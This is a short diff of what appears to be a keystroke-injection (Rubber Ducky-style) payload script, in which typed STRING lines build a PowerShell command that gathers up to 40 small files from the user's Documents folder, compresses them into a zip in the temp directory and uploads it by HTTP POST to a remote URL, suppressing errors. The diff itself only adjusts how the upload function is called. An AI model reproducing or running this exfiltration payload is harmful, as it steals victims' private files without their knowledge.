@@ -16,5 +16,5 @@ STRING h{}}else{try{(New-Object
 STRING  Net.WebClient).UploadFile($sg.u,'POST',$f)|Out-Null}catch{}}};$z=$env:TEMP+'\dc.zip';Get-Child
 STRING Item
 STRING  $env:USERPROFILE+'\Documents' -Recurse -Depth 2 -EA 0|Where {$_.Length -lt 5MB -and $_.Name
-STRING  -notlike '~$*'}|Select -First 40|Compress-Archive -DestinationPath $z -Force;UD $z"
+STRING  -notlike '~$*'}|Select -First 40|Compress-Archive -DestinationPath $z -Force;UD ($z)"
 ENTER
